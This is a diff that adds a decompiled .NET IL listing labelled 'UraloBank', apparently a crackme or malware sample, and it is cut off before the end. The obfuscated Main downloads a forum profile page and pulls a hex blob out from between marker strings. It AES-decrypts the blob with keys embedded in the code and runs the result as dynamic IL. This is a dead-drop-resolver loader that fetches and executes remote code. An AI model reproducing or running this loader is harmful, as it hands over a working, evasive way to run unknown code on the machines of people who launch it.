@@ -1,0 +1,697 @@
+// IL code: UraloBank
+.class private auto ansi '<Module>'
+{
+} // end of class <Module>
+
+.class public auto ansi abstract sealed beforefieldinit _0x7F2A
+	extends [System.Runtime]System.Object
+{
+	// Methods
+	.method public hidebysig static 
+		void _0x9C (
+			uint8[] _0x1aB,
+			uint8[] _0x4dE,
+			uint8 _0x7f
+		) cil managed 
+	{
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableContextAttribute::.ctor(uint8) = (
+			01 00 01 00 00
+		)
+		// Method begins at RVA 0x2048
+		// Header size: 12
+		// Code size: 136 (0x88)
+		.maxstack 6
+		.locals init (
+			[0] uint8[],
+			[1] int32
+		)
+
+		IL_0000: ldc.i4.6
+		IL_0001: newarr [System.Runtime]System.Byte
+		IL_0006: dup
+		IL_0007: ldtoken field valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=6' '<PrivateImplementationDetails>'::'5EDE9174F8E29A7B973109E111AFB3640980386C2CEFF0F7896E062A8499E6E3'
+		IL_000c: call void [System.Runtime]System.Runtime.CompilerServices.RuntimeHelpers::InitializeArray(class [System.Runtime]System.Array, valuetype [System.Runtime]System.RuntimeFieldHandle)
+		IL_0011: stloc.0
+		IL_0012: ldc.i4.4
+		IL_0013: stloc.1
+		IL_0014: ldstr "m_0x88F1"
+		IL_0019: ldtoken [System.Runtime]System.Void
+		IL_001e: call class [System.Runtime]System.Type [System.Runtime]System.Type::GetTypeFromHandle(valuetype [System.Runtime]System.RuntimeTypeHandle)
+		IL_0023: ldc.i4.2
+		IL_0024: newarr [System.Runtime]System.Type
+		IL_0029: dup
+		IL_002a: ldc.i4.0
+		IL_002b: ldtoken uint8[]
+		IL_0030: call class [System.Runtime]System.Type [System.Runtime]System.Type::GetTypeFromHandle(valuetype [System.Runtime]System.RuntimeTypeHandle)
+		IL_0035: stelem.ref
+		IL_0036: dup
+		IL_0037: ldc.i4.1
+		IL_0038: ldtoken [System.Runtime]System.Byte
+		IL_003d: call class [System.Runtime]System.Type [System.Runtime]System.Type::GetTypeFromHandle(valuetype [System.Runtime]System.RuntimeTypeHandle)
+		IL_0042: stelem.ref
+		IL_0043: ldtoken _0x7F2A
+		IL_0048: call class [System.Runtime]System.Type [System.Runtime]System.Type::GetTypeFromHandle(valuetype [System.Runtime]System.RuntimeTypeHandle)
+		IL_004d: callvirt instance class [System.Runtime]System.Reflection.Module [System.Runtime]System.Type::get_Module()
+		IL_0052: ldc.i4.1
+		IL_0053: newobj instance void [System.Reflection.Emit.Lightweight]System.Reflection.Emit.DynamicMethod::.ctor(string, class [System.Runtime]System.Type, class [System.Runtime]System.Type[], class [System.Runtime]System.Reflection.Module, bool)
+		IL_0058: dup
+		IL_0059: callvirt instance class [System.Reflection.Emit.Lightweight]System.Reflection.Emit.DynamicILInfo [System.Reflection.Emit.Lightweight]System.Reflection.Emit.DynamicMethod::GetDynamicILInfo()
+		IL_005e: dup
+		IL_005f: ldloc.0
+		IL_0060: callvirt instance void [System.Reflection.Emit.Lightweight]System.Reflection.Emit.DynamicILInfo::SetLocalSignature(uint8[])
+		IL_0065: ldarg.0
+		IL_0066: ldloc.1
+		IL_0067: callvirt instance void [System.Reflection.Emit.Lightweight]System.Reflection.Emit.DynamicILInfo::SetCode(uint8[], int32)
+		IL_006c: ldtoken class [System.Runtime]System.Action`2<uint8[], uint8>
+		IL_0071: call class [System.Runtime]System.Type [System.Runtime]System.Type::GetTypeFromHandle(valuetype [System.Runtime]System.RuntimeTypeHandle)
+		IL_0076: callvirt instance class [System.Runtime]System.Delegate [System.Runtime]System.Reflection.MethodInfo::CreateDelegate(class [System.Runtime]System.Type)
+		IL_007b: castclass class [System.Runtime]System.Action`2<uint8[], uint8>
+		IL_0080: ldarg.1
+		IL_0081: ldarg.2
+		IL_0082: callvirt instance void class [System.Runtime]System.Action`2<uint8[], uint8>::Invoke(!0, !1)
+		IL_0087: ret
+	} // end of method _0x7F2A::_0x9C
+
+} // end of class _0x7F2A
+
+.class private auto ansi Program
+	extends [System.Runtime]System.Object
+{
+	.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableContextAttribute::.ctor(uint8) = (
+		01 00 01 00 00
+	)
+	.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableAttribute::.ctor(uint8) = (
+		01 00 00 00 00
+	)
+	// Nested Types
+	.class nested private auto ansi sealed beforefieldinit '<Main>d__4'
+		extends [System.Runtime]System.ValueType
+		implements .custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableAttribute::.ctor(uint8) = (
+			01 00 00 00 00
+		)
+		[System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine
+	{
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.CompilerGeneratedAttribute::.ctor() = (
+			01 00 00 00
+		)
+		// Fields
+		.field public int32 '<>1__state'
+		.field public valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder '<>t__builder'
+		.field private class [System.Net.Http]System.Net.Http.HttpClientHandler '<_0x_hnd>5__2'
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableAttribute::.ctor(uint8) = (
+			01 00 00 00 00
+		)
+		.field private class [System.Net.Http]System.Net.Http.HttpClient '<_0x_cli>5__3'
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableAttribute::.ctor(uint8) = (
+			01 00 00 00 00
+		)
+		.field private valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string> '<>u__1'
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.NullableAttribute::.ctor(uint8[]) = (
+			01 00 02 00 00 00 00 01 00 00
+		)
+
+		// Methods
+		.method private final hidebysig newslot virtual 
+			instance void MoveNext () cil managed 
+		{
+			.override method instance void [System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine::MoveNext()
+			// Method begins at RVA 0x22b0
+			// Header size: 12
+			// Code size: 492 (0x1ec)
+			.maxstack 5
+			.locals init (
+				[0] int32,
+				[1] string,
+				[2] class [System.Text.RegularExpressions]System.Text.RegularExpressions.Match,
+				[3] uint8[],
+				[4] uint8[],
+				[5] uint8[],
+				[6] uint8[],
+				[7] uint8[],
+				[8] uint8,
+				[9] valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string>,
+				[10] class [System.Runtime]System.Exception
+			)
+
+			IL_0000: ldarg.0
+			IL_0001: ldfld int32 Program/'<Main>d__4'::'<>1__state'
+			IL_0006: stloc.0
+			.try
+			{
+				IL_0007: ldloc.0
+				IL_0008: brfalse.s IL_0010
+
+				IL_000a: ldstr "https://codeby.net/members/zerros.210797/"
+				IL_000f: stloc.1
+
+				IL_0010: nop
+				.try
+				{
+					IL_0011: ldloc.0
+					IL_0012: brfalse.s IL_0026
+
+					IL_0014: ldarg.0
+					IL_0015: newobj instance void [System.Net.Http]System.Net.Http.HttpClientHandler::.ctor()
+					IL_001a: dup
+					IL_001b: ldc.i4.1
+					IL_001c: callvirt instance void [System.Net.Http]System.Net.Http.HttpClientHandler::set_AllowAutoRedirect(bool)
+					IL_0021: stfld class [System.Net.Http]System.Net.Http.HttpClientHandler Program/'<Main>d__4'::'<_0x_hnd>5__2'
+
+					IL_0026: nop
+					.try
+					{
+						IL_0027: ldloc.0
+						IL_0028: brfalse.s IL_003b
+
+						IL_002a: ldarg.0
+						IL_002b: ldarg.0
+						IL_002c: ldfld class [System.Net.Http]System.Net.Http.HttpClientHandler Program/'<Main>d__4'::'<_0x_hnd>5__2'
+						IL_0031: newobj instance void [System.Net.Http]System.Net.Http.HttpClient::.ctor(class [System.Net.Http]System.Net.Http.HttpMessageHandler)
+						IL_0036: stfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+
+						IL_003b: nop
+						.try
+						{
+							IL_003c: ldloc.0
+							IL_003d: brfalse.s IL_00b3
+
+							IL_003f: ldarg.0
+							IL_0040: ldfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+							IL_0045: callvirt instance class [System.Net.Http]System.Net.Http.Headers.HttpRequestHeaders [System.Net.Http]System.Net.Http.HttpClient::get_DefaultRequestHeaders()
+							IL_004a: ldstr "User-Agent"
+							IL_004f: ldstr "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+							IL_0054: callvirt instance void [System.Net.Http]System.Net.Http.Headers.HttpHeaders::Add(string, string)
+							IL_0059: ldarg.0
+							IL_005a: ldfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+							IL_005f: callvirt instance class [System.Net.Http]System.Net.Http.Headers.HttpRequestHeaders [System.Net.Http]System.Net.Http.HttpClient::get_DefaultRequestHeaders()
+							IL_0064: ldstr "Accept"
+							IL_0069: ldstr "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+							IL_006e: callvirt instance void [System.Net.Http]System.Net.Http.Headers.HttpHeaders::Add(string, string)
+							IL_0073: ldarg.0
+							IL_0074: ldfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+							IL_0079: ldloc.1
+							IL_007a: callvirt instance class [System.Runtime]System.Threading.Tasks.Task`1<string> [System.Net.Http]System.Net.Http.HttpClient::GetStringAsync(string)
+							IL_007f: callvirt instance valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<!0> class [System.Runtime]System.Threading.Tasks.Task`1<string>::GetAwaiter()
+							IL_0084: stloc.s 9
+							IL_0086: ldloca.s 9
+							IL_0088: call instance bool valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string>::get_IsCompleted()
+							IL_008d: brtrue.s IL_00d0
+
+							IL_008f: ldarg.0
+							IL_0090: ldc.i4.0
+							IL_0091: dup
+							IL_0092: stloc.0
+							IL_0093: stfld int32 Program/'<Main>d__4'::'<>1__state'
+							IL_0098: ldarg.0
+							IL_0099: ldloc.s 9
+							IL_009b: stfld valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string> Program/'<Main>d__4'::'<>u__1'
+							IL_00a0: ldarg.0
+							IL_00a1: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+							IL_00a6: ldloca.s 9
+							IL_00a8: ldarg.0
+							IL_00a9: call instance void [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::AwaitUnsafeOnCompleted<valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string>, valuetype Program/'<Main>d__4'>(!!0&, !!1&)
+							IL_00ae: leave IL_01eb
+
+							IL_00b3: ldarg.0
+							IL_00b4: ldfld valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string> Program/'<Main>d__4'::'<>u__1'
+							IL_00b9: stloc.s 9
+							IL_00bb: ldarg.0
+							IL_00bc: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string> Program/'<Main>d__4'::'<>u__1'
+							IL_00c1: initobj valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string>
+							IL_00c7: ldarg.0
+							IL_00c8: ldc.i4.m1
+							IL_00c9: dup
+							IL_00ca: stloc.0
+							IL_00cb: stfld int32 Program/'<Main>d__4'::'<>1__state'
+
+							IL_00d0: ldloca.s 9
+							IL_00d2: call instance !0 valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter`1<string>::GetResult()
+							IL_00d7: ldstr "R2GUL@RBYT2S###([0-9a-fA-F]+)###R2GUL@RBYT2S"
+							IL_00dc: call class [System.Text.RegularExpressions]System.Text.RegularExpressions.Match [System.Text.RegularExpressions]System.Text.RegularExpressions.Regex::Match(string, string)
+							IL_00e1: stloc.2
+							IL_00e2: ldloc.2
+							IL_00e3: callvirt instance bool [System.Text.RegularExpressions]System.Text.RegularExpressions.Group::get_Success()
+							IL_00e8: brtrue.s IL_00ef
+
+							IL_00ea: leave IL_01d8
+
+							IL_00ef: ldloc.2
+							IL_00f0: callvirt instance class [System.Text.RegularExpressions]System.Text.RegularExpressions.GroupCollection [System.Text.RegularExpressions]System.Text.RegularExpressions.Match::get_Groups()
+							IL_00f5: ldc.i4.1
+							IL_00f6: callvirt instance class [System.Text.RegularExpressions]System.Text.RegularExpressions.Group [System.Text.RegularExpressions]System.Text.RegularExpressions.GroupCollection::get_Item(int32)
+							IL_00fb: callvirt instance string [System.Text.RegularExpressions]System.Text.RegularExpressions.Capture::get_Value()
+							IL_0100: call uint8[] [System.Runtime]System.Convert::FromHexString(string)
+							IL_0105: stloc.3
+							IL_0106: ldloc.3
+							IL_0107: ldlen
+							IL_0108: conv.i4
+							IL_0109: ldc.i4.s 16
+							IL_010b: bge.s IL_0112
+
+							IL_010d: leave IL_01d8
+
+							IL_0112: ldc.i4.s 16
+							IL_0114: newarr [System.Runtime]System.Byte
+							IL_0119: stloc.s 4
+							IL_011b: ldloc.3
+							IL_011c: ldlen
+							IL_011d: conv.i4
+							IL_011e: ldc.i4.s 16
+							IL_0120: sub
+							IL_0121: newarr [System.Runtime]System.Byte
+							IL_0126: stloc.s 5
+							IL_0128: ldloc.3
+							IL_0129: ldc.i4.0
+							IL_012a: ldloc.s 4
+							IL_012c: ldc.i4.0
+							IL_012d: ldc.i4.s 16
+							IL_012f: call void [System.Runtime]System.Buffer::BlockCopy(class [System.Runtime]System.Array, int32, class [System.Runtime]System.Array, int32, int32)
+							IL_0134: ldloc.3
+							IL_0135: ldc.i4.s 16
+							IL_0137: ldloc.s 5
+							IL_0139: ldc.i4.0
+							IL_013a: ldloc.s 5
+							IL_013c: ldlen
+							IL_013d: conv.i4
+							IL_013e: call void [System.Runtime]System.Buffer::BlockCopy(class [System.Runtime]System.Array, int32, class [System.Runtime]System.Array, int32, int32)
+							IL_0143: ldloc.s 5
+							IL_0145: ldsfld uint8[] Program::_0xCC_k
+							IL_014a: ldloc.s 4
+							IL_014c: call uint8[] Program::_0xDF(uint8[], uint8[], uint8[])
+							IL_0151: stloc.s 6
+							IL_0153: ldc.i4.s 35
+							IL_0155: newarr [System.Runtime]System.Byte
+							IL_015a: dup
+							IL_015b: ldtoken field valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=35' '<PrivateImplementationDetails>'::A930F06C2884767C13C9A67D8C9D6420155B86B1F420FD1E55B3CF38B5A589CA
+							IL_0160: call void [System.Runtime]System.Runtime.CompilerServices.RuntimeHelpers::InitializeArray(class [System.Runtime]System.Array, valuetype [System.Runtime]System.RuntimeFieldHandle)
+							IL_0165: stloc.s 7
+							IL_0167: ldc.i4.s 65
+							IL_0169: stloc.s 8
+							IL_016b: ldloc.s 6
+							IL_016d: ldloc.s 7
+							IL_016f: ldloc.s 8
+							IL_0171: call void _0x7F2A::_0x9C(uint8[], uint8[], uint8)
+							IL_0176: leave.s IL_0190
+						} // end .try
+						finally
+						{
+							IL_0178: ldloc.0
+							IL_0179: ldc.i4.0
+							IL_017a: bge.s IL_018f
+
+							IL_017c: ldarg.0
+							IL_017d: ldfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+							IL_0182: brfalse.s IL_018f
+
+							IL_0184: ldarg.0
+							IL_0185: ldfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+							IL_018a: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+							IL_018f: endfinally
+						} // end handler
+
+						IL_0190: leave.s IL_01aa
+					} // end .try
+					finally
+					{
+						IL_0192: ldloc.0
+						IL_0193: ldc.i4.0
+						IL_0194: bge.s IL_01a9
+
+						IL_0196: ldarg.0
+						IL_0197: ldfld class [System.Net.Http]System.Net.Http.HttpClientHandler Program/'<Main>d__4'::'<_0x_hnd>5__2'
+						IL_019c: brfalse.s IL_01a9
+
+						IL_019e: ldarg.0
+						IL_019f: ldfld class [System.Net.Http]System.Net.Http.HttpClientHandler Program/'<Main>d__4'::'<_0x_hnd>5__2'
+						IL_01a4: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+						IL_01a9: endfinally
+					} // end handler
+
+					IL_01aa: ldarg.0
+					IL_01ab: ldnull
+					IL_01ac: stfld class [System.Net.Http]System.Net.Http.HttpClientHandler Program/'<Main>d__4'::'<_0x_hnd>5__2'
+					IL_01b1: ldarg.0
+					IL_01b2: ldnull
+					IL_01b3: stfld class [System.Net.Http]System.Net.Http.HttpClient Program/'<Main>d__4'::'<_0x_cli>5__3'
+					IL_01b8: leave.s IL_01bd
+				} // end .try
+				catch [System.Runtime]System.Exception
+				{
+					IL_01ba: pop
+					IL_01bb: leave.s IL_01d8
+				} // end handler
+
+				IL_01bd: leave.s IL_01d8
+			} // end .try
+			catch [System.Runtime]System.Exception
+			{
+				IL_01bf: stloc.s 10
+				IL_01c1: ldarg.0
+				IL_01c2: ldc.i4.s -2
+				IL_01c4: stfld int32 Program/'<Main>d__4'::'<>1__state'
+				IL_01c9: ldarg.0
+				IL_01ca: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+				IL_01cf: ldloc.s 10
+				IL_01d1: call instance void [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::SetException(class [System.Runtime]System.Exception)
+				IL_01d6: leave.s IL_01eb
+			} // end handler
+
+			IL_01d8: ldarg.0
+			IL_01d9: ldc.i4.s -2
+			IL_01db: stfld int32 Program/'<Main>d__4'::'<>1__state'
+			IL_01e0: ldarg.0
+			IL_01e1: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+			IL_01e6: call instance void [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::SetResult()
+
+			IL_01eb: ret
+		} // end of method '<Main>d__4'::MoveNext
+
+		.method private final hidebysig newslot virtual 
+			instance void SetStateMachine (
+				class [System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine stateMachine
+			) cil managed 
+		{
+			.custom instance void [System.Runtime]System.Diagnostics.DebuggerHiddenAttribute::.ctor() = (
+				01 00 00 00
+			)
+			.override method instance void [System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine::SetStateMachine(class [System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine)
+			// Method begins at RVA 0x250c
+			// Header size: 1
+			// Code size: 13 (0xd)
+			.maxstack 8
+
+			IL_0000: ldarg.0
+			IL_0001: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+			IL_0006: ldarg.1
+			IL_0007: call instance void [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::SetStateMachine(class [System.Runtime]System.Runtime.CompilerServices.IAsyncStateMachine)
+			IL_000c: ret
+		} // end of method '<Main>d__4'::SetStateMachine
+
+	} // end of class <Main>d__4
+
+
+	// Fields
+	.field private static initonly uint8[] _0xAA1
+	.field private static initonly uint8[] _0xBB2
+	.field private static initonly uint8[] _0xCC_k
+
+	// Methods
+	.method private hidebysig specialname rtspecialname static 
+		void .cctor () cil managed 
+	{
+		// Method begins at RVA 0x20dc
+		// Header size: 12
+		// Code size: 126 (0x7e)
+		.maxstack 5
+
+		IL_0000: ldc.i4.s 16
+		IL_0002: newarr [System.Runtime]System.Byte
+		IL_0007: dup
+		IL_0008: ldtoken field valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=16' '<PrivateImplementationDetails>'::D613F8A1806C1CED532FE2A74C4063F7D1D60C805711D57984C1DC9236A400DE
+		IL_000d: call void [System.Runtime]System.Runtime.CompilerServices.RuntimeHelpers::InitializeArray(class [System.Runtime]System.Array, valuetype [System.Runtime]System.RuntimeFieldHandle)
+		IL_0012: stsfld uint8[] Program::_0xAA1
+		IL_0017: ldc.i4.s 16
+		IL_0019: newarr [System.Runtime]System.Byte
+		IL_001e: dup
+		IL_001f: ldtoken field valuetype '<PrivateImplementationDetails>'/'__StaticArrayInitTypeSize=16' '<PrivateImplementationDetails>'::AF74CD88ABE1462BCDBC7236D40C3500216C70E92119AF9A31C6222DB10434EE
+		IL_0024: call void [System.Runtime]System.Runtime.CompilerServices.RuntimeHelpers::InitializeArray(class [System.Runtime]System.Array, valuetype [System.Runtime]System.RuntimeFieldHandle)
+		IL_0029: stsfld uint8[] Program::_0xBB2
+		IL_002e: ldsfld uint8[] Program::_0xAA1
+		IL_0033: ldlen
+		IL_0034: conv.i4
+		IL_0035: ldsfld uint8[] Program::_0xBB2
+		IL_003a: ldlen
+		IL_003b: conv.i4
+		IL_003c: add
+		IL_003d: newarr [System.Runtime]System.Byte
+		IL_0042: stsfld uint8[] Program::_0xCC_k
+		IL_0047: ldsfld uint8[] Program::_0xAA1
+		IL_004c: ldc.i4.0
+		IL_004d: ldsfld uint8[] Program::_0xCC_k
+		IL_0052: ldc.i4.0
+		IL_0053: ldsfld uint8[] Program::_0xAA1
+		IL_0058: ldlen
+		IL_0059: conv.i4
+		IL_005a: call void [System.Runtime]System.Buffer::BlockCopy(class [System.Runtime]System.Array, int32, class [System.Runtime]System.Array, int32, int32)
+		IL_005f: ldsfld uint8[] Program::_0xBB2
+		IL_0064: ldc.i4.0
+		IL_0065: ldsfld uint8[] Program::_0xCC_k
+		IL_006a: ldsfld uint8[] Program::_0xAA1
+		IL_006f: ldlen
+		IL_0070: conv.i4
+		IL_0071: ldsfld uint8[] Program::_0xBB2
+		IL_0076: ldlen
+		IL_0077: conv.i4
+		IL_0078: call void [System.Runtime]System.Buffer::BlockCopy(class [System.Runtime]System.Array, int32, class [System.Runtime]System.Array, int32, int32)
+		IL_007d: ret
+	} // end of method Program::.cctor
+
+	.method private hidebysig static 
+		class [System.Runtime]System.Threading.Tasks.Task Main () cil managed 
+	{
+		.custom instance void [System.Runtime]System.Runtime.CompilerServices.AsyncStateMachineAttribute::.ctor(class [System.Runtime]System.Type) = (
+			01 00 12 50 72 6f 67 72 61 6d 2b 3c 4d 61 69 6e
+			3e 64 5f 5f 34 00 00
+		)
+		// Method begins at RVA 0x2168
+		// Header size: 12
+		// Code size: 47 (0x2f)
+		.maxstack 2
+		.locals init (
+			[0] valuetype Program/'<Main>d__4'
+		)
+
+		IL_0000: ldloca.s 0
+		IL_0002: call valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::Create()
+		IL_0007: stfld valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+		IL_000c: ldloca.s 0
+		IL_000e: ldc.i4.m1
+		IL_000f: stfld int32 Program/'<Main>d__4'::'<>1__state'
+		IL_0014: ldloca.s 0
+		IL_0016: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+		IL_001b: ldloca.s 0
+		IL_001d: call instance void [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::Start<valuetype Program/'<Main>d__4'>(!!0&)
+		IL_0022: ldloca.s 0
+		IL_0024: ldflda valuetype [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder Program/'<Main>d__4'::'<>t__builder'
+		IL_0029: call instance class [System.Runtime]System.Threading.Tasks.Task [System.Runtime]System.Runtime.CompilerServices.AsyncTaskMethodBuilder::get_Task()
+		IL_002e: ret
+	} // end of method Program::Main
+
+	.method private hidebysig static 
+		uint8[] _0xDF (
+			uint8[] _0x_c,
+			uint8[] _0x_k,
+			uint8[] _0x_v
+		) cil managed 
+	{
+		// Method begins at RVA 0x21a4
+		// Header size: 12
+		// Code size: 149 (0x95)
+		.maxstack 3
+		.locals init (
+			[0] class [System.Security.Cryptography]System.Security.Cryptography.Aes,
+			[1] class [System.Security.Cryptography]System.Security.Cryptography.ICryptoTransform,
+			[2] class [System.Runtime]System.IO.MemoryStream,
+			[3] class [System.Security.Cryptography]System.Security.Cryptography.CryptoStream,
+			[4] class [System.Runtime]System.IO.MemoryStream,
+			[5] uint8[]
+		)
+
+		IL_0000: call class [System.Security.Cryptography]System.Security.Cryptography.Aes [System.Security.Cryptography]System.Security.Cryptography.Aes::Create()
+		IL_0005: stloc.0
+		.try
+		{
+			IL_0006: ldloc.0
+			IL_0007: ldc.i4 256
+			IL_000c: callvirt instance void [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::set_KeySize(int32)
+			IL_0011: ldloc.0
+			IL_0012: ldarg.1
+			IL_0013: callvirt instance void [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::set_Key(uint8[])
+			IL_0018: ldloc.0
+			IL_0019: ldarg.2
+			IL_001a: callvirt instance void [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::set_IV(uint8[])
+			IL_001f: ldloc.0
+			IL_0020: ldc.i4.1
+			IL_0021: callvirt instance void [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::set_Mode(valuetype [System.Security.Cryptography]System.Security.Cryptography.CipherMode)
+			IL_0026: ldloc.0
+			IL_0027: ldc.i4.2
+			IL_0028: callvirt instance void [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::set_Padding(valuetype [System.Security.Cryptography]System.Security.Cryptography.PaddingMode)
+			IL_002d: ldloc.0
+			IL_002e: callvirt instance class [System.Security.Cryptography]System.Security.Cryptography.ICryptoTransform [System.Security.Cryptography]System.Security.Cryptography.SymmetricAlgorithm::CreateDecryptor()
+			IL_0033: stloc.1
+			.try
+			{
+				IL_0034: ldarg.0
+				IL_0035: newobj instance void [System.Runtime]System.IO.MemoryStream::.ctor(uint8[])
+				IL_003a: stloc.2
+				.try
+				{
+					IL_003b: ldloc.2
+					IL_003c: ldloc.1
+					IL_003d: ldc.i4.0
+					IL_003e: newobj instance void [System.Security.Cryptography]System.Security.Cryptography.CryptoStream::.ctor(class [System.Runtime]System.IO.Stream, class [System.Security.Cryptography]System.Security.Cryptography.ICryptoTransform, valuetype [System.Security.Cryptography]System.Security.Cryptography.CryptoStreamMode)
+					IL_0043: stloc.3
+					.try
+					{
+						IL_0044: newobj instance void [System.Runtime]System.IO.MemoryStream::.ctor()
+						IL_0049: stloc.s 4
+						.try
+						{
+							IL_004b: ldloc.3
+							IL_004c: ldloc.s 4
+							IL_004e: callvirt instance void [System.Runtime]System.IO.Stream::CopyTo(class [System.Runtime]System.IO.Stream)
+							IL_0053: ldloc.s 4
+							IL_0055: callvirt instance uint8[] [System.Runtime]System.IO.MemoryStream::ToArray()
+							IL_005a: stloc.s 5
+							IL_005c: leave.s IL_0092
+						} // end .try
+						finally
+						{
+							IL_005e: ldloc.s 4
+							IL_0060: brfalse.s IL_0069
+
+							IL_0062: ldloc.s 4
+							IL_0064: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+							IL_0069: endfinally
+						} // end handler
+					} // end .try
+					finally
+					{
+						IL_006a: ldloc.3
+						IL_006b: brfalse.s IL_0073
+
+						IL_006d: ldloc.3
+						IL_006e: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+						IL_0073: endfinally
+					} // end handler
+				} // end .try
+				finally
+				{
+					IL_0074: ldloc.2
+					IL_0075: brfalse.s IL_007d
+
+					IL_0077: ldloc.2
+					IL_0078: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+					IL_007d: endfinally
+				} // end handler
+			} // end .try
+			finally
+			{
+				IL_007e: ldloc.1
+				IL_007f: brfalse.s IL_0087
+
+				IL_0081: ldloc.1
+				IL_0082: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+				IL_0087: endfinally
+			} // end handler
+		} // end .try
+		finally
+		{
+			IL_0088: ldloc.0
+			IL_0089: brfalse.s IL_0091
+
+			IL_008b: ldloc.0
+			IL_008c: callvirt instance void [System.Runtime]System.IDisposable::Dispose()
+
+			IL_0091: endfinally
+		} // end handler
+
+		IL_0092: ldloc.s 5
+		IL_0094: ret
+	} // end of method Program::_0xDF
+
+	.method public hidebysig specialname rtspecialname 
+		instance void .ctor () cil managed 
+	{
+		// Method begins at RVA 0x2288
+		// Header size: 1
+		// Code size: 7 (0x7)
+		.maxstack 8
+
+		IL_0000: ldarg.0
+		IL_0001: call instance void [System.Runtime]System.Object::.ctor()
+		IL_0006: ret
+	} // end of method Program::.ctor
+
+	.method private hidebysig specialname static 
+		void '<Main>' () cil managed 
+	{
+		// Method begins at RVA 0x2290
+		// Header size: 12
+		// Code size: 19 (0x13)
+		.maxstack 1
+		.entrypoint
+		.locals init (
+			[0] valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter
+		)
+
+		IL_0000: call class [System.Runtime]System.Threading.Tasks.Task Program::Main()
+		IL_0005: callvirt instance valuetype [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter [System.Runtime]System.Threading.Tasks.Task::GetAwaiter()
+		IL_000a: stloc.0
+		IL_000b: ldloca.s 0
+		IL_000d: call instance void [System.Runtime]System.Runtime.CompilerServices.TaskAwaiter::GetResult()
+		IL_0012: ret
+	} // end of method Program::'<Main>'
+
+} // end of class Program
+
+.class private auto ansi sealed '<PrivateImplementationDetails>'
+	extends [System.Runtime]System.Object
+{
+	.custom instance void [System.Runtime]System.Runtime.CompilerServices.CompilerGeneratedAttribute::.ctor() = (
+		01 00 00 00
+	)
+	// Nested Types
+	.class nested assembly explicit ansi sealed '__StaticArrayInitTypeSize=6'
+		extends [System.Runtime]System.ValueType
+	{
